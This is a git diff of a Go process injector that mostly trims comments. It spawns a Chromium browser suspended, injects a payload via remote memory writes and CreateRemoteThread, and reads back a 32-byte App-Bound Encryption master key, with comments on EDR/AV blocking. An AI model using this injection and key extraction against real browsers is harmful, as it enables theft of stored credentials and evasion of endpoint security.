@@ -100,8 +100,6 @@ func (r *Reflective) Inject(exePath string, payload []byte, env map[string]strin
 	return result.Key, nil
 }
 
-// scratchResult is the structured view of the 12-byte diagnostic header (marker..com_err) plus the
-// optional 32-byte master key the payload publishes back into the remote process's scratch region.
 type scratchResult struct {
 	Marker  byte
 	Status  byte
@@ -133,9 +131,7 @@ func validateAndLocateLoader(payload []byte) (uint32, error) {
 	return off, nil
 }
 
-// spawnSuspended launches exePath with its primary thread suspended. The browser's normal startup
-// path is never resumed; only the remote Bootstrap thread runs, matching the ABE reference injector
-// and avoiding any top-level Chromium UI.
+// spawnSuspended never resumes the browser's own thread, so only Bootstrap runs and no Chromium window appears.
 func spawnSuspended(exePath string) (*windows.ProcessInformation, error) {
 	exePtr, err := syscall.UTF16PtrFromString(exePath)
 	if err != nil {
@@ -177,8 +173,7 @@ func writeRemotePayload(proc windows.Handle, payload []byte) (uintptr, error) {
 	if _, err := winapi.VirtualProtectEx(proc, remoteBase, uintptr(len(payload)), uint32(windows.PAGE_EXECUTE_READ)); err != nil {
 		return 0, fmt.Errorf("injector: protect payload: %w", err)
 	}
-	// Required before the region is executed. Bootstrap flushes again once it has mapped the
-	// payload's own sections, but that runs too late to cover its own first instruction.
+	// Bootstrap flushes again after mapping its sections, too late to cover its own first instruction.
 	if err := winapi.FlushInstructionCache(proc, remoteBase, uintptr(len(payload))); err != nil {
 		return 0, fmt.Errorf("injector: flush instruction cache: %w", err)
 	}
@@ -186,8 +181,7 @@ func writeRemotePayload(proc windows.Handle, payload []byte) (uintptr, error) {
 }
 
 func allocateScratch(proc windows.Handle) (uintptr, error) {
-	// Keep the old scratch offsets stable for diagnostics/key reads, but place the scratch area in
-	// its own RW allocation so the raw payload image can be execute-only after writing.
+	// Scratch gets its own RW block so the payload image can stay execute-only; it keeps the old offsets.
 	const scratchSize = bootstrap.KeyOffset + bootstrap.KeyLen
 	remoteBase, err := winapi.VirtualAllocEx(proc,
 		uintptr(scratchSize),
@@ -200,9 +194,7 @@ func allocateScratch(proc windows.Handle) (uintptr, error) {
 	return remoteBase, nil
 }
 
-// encodeBootstrapParams lays out the C BootstrapParams struct using the cgo-generated field
-// offsets, so a field added or reordered in bootstrap_layout.h shows up as a layout.go diff
-// rather than as a silently misread pointer inside the target process.
+// encodeBootstrapParams uses the generated offsets, so a layout change shows as a layout.go diff, not a bad pointer.
 func encodeBootstrapParams(scratchBase uintptr) ([]byte, error) {
 	fields := []struct {
 		offset int
@@ -259,17 +251,14 @@ func writeBootstrapParams(proc windows.Handle, scratchBase uintptr) (uintptr, er
 	return remoteBase, nil
 }
 
-// stillActive is the Windows STILL_ACTIVE exit code. GetExitCodeProcess returns this while the
-// process is still running; any other value means the process has already terminated.
+// stillActive is STILL_ACTIVE, the exit code GetExitCodeProcess reports for a process that is still running.
 const stillActive uint32 = 259
 
 func runAndWait(proc windows.Handle, remoteBase uintptr, loaderRVA uint32, param uintptr, wait time.Duration) error {
 	entry := remoteBase + uintptr(loaderRVA)
 	hThread, err := winapi.CreateRemoteThread(proc, entry, param)
 	if err != nil {
-		// Diagnostic: distinguish a dead target (Chrome self-exited before we could inject — policy,
-		// version, UDD-restriction, sandbox-init failure) from a live target whose NtCreateThreadEx
-		// was blocked by an EDR/AV hook. The remediation is very different in each case.
+		// A dead target and an EDR-blocked live one need different fixes, so the error says which it was.
 		var exitCode uint32
 		if gecErr := windows.GetExitCodeProcess(proc, &exitCode); gecErr == nil {
 			if exitCode == stillActive {
@@ -295,12 +284,9 @@ func runAndWait(proc windows.Handle, remoteBase uintptr, loaderRVA uint32, param
 	}
 }
 
-// readScratch pulls the payload's diagnostic header and (on success) the master key out of the target
-// process's scratch region. A non-nil error means our own ReadProcessMemory call failed (distinct from
-// the payload reporting a structured failure via result.Status/ErrCode/HResult).
+// readScratch errs only when our own read fails; a failure the payload reports comes back in the result.
 func readScratch(proc windows.Handle, remoteBase uintptr) (scratchResult, error) {
-	// hdr covers offsets 0x28..0x33: marker, status, extract_err_code, _reserved, hresult (LE u32),
-	// com_err (LE u32).
+	// hdr is offsets 0x28..0x33: marker, status, err code, reserved, then hresult and com_err as LE u32.
 	var hdr [12]byte
 	var n uintptr
 	if err := windows.ReadProcessMemory(proc,
@@ -335,8 +321,7 @@ func readScratch(proc windows.Handle, remoteBase uintptr) (scratchResult, error)
 	return result, nil
 }
 
-// setEnvTemporarily mutates the current process's env; NOT concurrency-safe. Callers must serialize
-// Inject calls.
+// setEnvTemporarily changes this process's env for the child to inherit, so Inject calls must not overlap.
 func setEnvTemporarily(env map[string]string) func() {
 	if len(env) == 0 {
 		return func() {}
